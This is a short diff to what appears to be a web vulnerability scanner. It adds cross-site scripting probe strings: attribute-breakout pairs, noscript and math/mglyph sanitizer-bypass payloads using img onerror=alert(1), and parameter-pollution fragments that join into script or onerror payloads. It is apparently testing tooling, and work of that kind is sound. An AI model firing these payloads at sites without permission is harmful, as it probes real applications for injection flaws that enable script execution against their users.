@@ -38,8 +38,14 @@ _SEEN = set()
 PAIRS = [
     ("<svg 1='", "'onload=alert(1)>"),
     ("<svg/1='", "'onload=alert(1)>"),
+    ('<noscript><p title="', '</noscript><img src=x onerror=alert(1)>">'),
+    ("<math><mtext><table><mglyph><style>", "<img src=x onerror=alert(1)>"),
 ]
-HPP_FRAGMENTS = ["<script/", "/src=data:", ",alert(1)>"]
+HPP_FRAGMENTS = [
+    "<script/", "/src=data:", ",alert(1)>",
+    "<img src=x onerror=", "alert(1)>",
+    "<svg onload=", "alert(1)>",
+]
 
 
 def finding(severity, title, url, detail="", evidence="", confidence="candidate"):
